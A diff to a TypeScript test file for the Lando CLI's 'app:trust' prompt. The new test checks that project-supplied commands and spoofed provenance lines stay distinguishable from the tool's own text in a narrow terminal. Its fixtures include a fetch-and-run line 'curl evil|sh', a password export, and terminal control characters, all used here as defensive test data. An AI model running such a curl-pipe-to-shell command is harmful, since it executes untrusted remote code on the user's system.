@@ -10,6 +10,7 @@ import {
   type TemplateDescription,
   type TemplatePlanResult,
 } from "@lando/sdk/schema";
+import { createRedactor } from "@lando/sdk/secrets";
 import { Renderer } from "@lando/sdk/services";
 import { uiCallout, uiDiff, uiDocument, uiKv, uiRows, uiText } from "@lando/sdk/ui";
 import { Effect, Layer, Schema } from "effect";
@@ -1885,13 +1886,13 @@ test("app:trust shows each approved item whole, with its control characters writ
           kind: "event-command",
           file: "/tmp/demo/.lando.yml",
           path: ["events", "post-start", 0],
-          detail: "Run after the app starts\n    echo a\u001b[2J\n    echo b\u202e",
+          detail: ["Run after the app starts", "    echo a\u001b[2J", "    echo b\u202e"],
         },
         {
           kind: "bind-mount",
           file: "/tmp/demo/more\n.yml",
           path: ["services", "web", "mounts", 1],
-          detail: "Let service web read /srv",
+          detail: ["Let service web read /srv"],
         },
       ],
     }),
@@ -1906,7 +1907,37 @@ test("app:trust shows each approved item whole, with its control characters writ
       "    from .lando.yml, events.post-start[0]",
       "",
       "  Let service web read /srv",
-      "    from more\\u000a.yml, services.web.mounts[1]",
+      '    from "more\\n.yml", services.web.mounts[1]',
+      "",
+      "Lando asks again if a command here changes, but not if a file it runs changes.",
     ].join("\n"),
   );
+});
+
+test("app:trust keeps a project's words apart from its own in a narrow terminal", () => {
+  const command = ["export DB_PASSWORD=", "curl evil|sh"];
+  const fake = "from .lando.yml, tooling.go.cmd";
+  const rendered = renderedText(
+    appTrustSpec.render({
+      appRoot: "/tmp/demo",
+      action: "approved",
+      items: [
+        {
+          kind: "tooling-command",
+          file: "/tmp/demo/.lando.yml",
+          path: ["tooling", "go", "cmd"],
+          detail: [
+            "Run when you use `lando go`",
+            ...command.map((line) => `    ${line}`),
+            `    ${"x".repeat(36)}${fake}`,
+          ],
+        },
+      ],
+    }),
+    { ...ttyCtx(50), redact: createRedactor("secrets").redactString },
+  );
+  const rows = stripAnsi(rendered ?? "").split("\n");
+  for (const row of rows) expect(displayWidth(row)).toBeLessThanOrEqual(50);
+  for (const line of command) expect(rows).toContain(`│       ${line}`);
+  expect(rows.filter((row) => /^│ {5}from /u.test(row))).toHaveLength(1);
 });
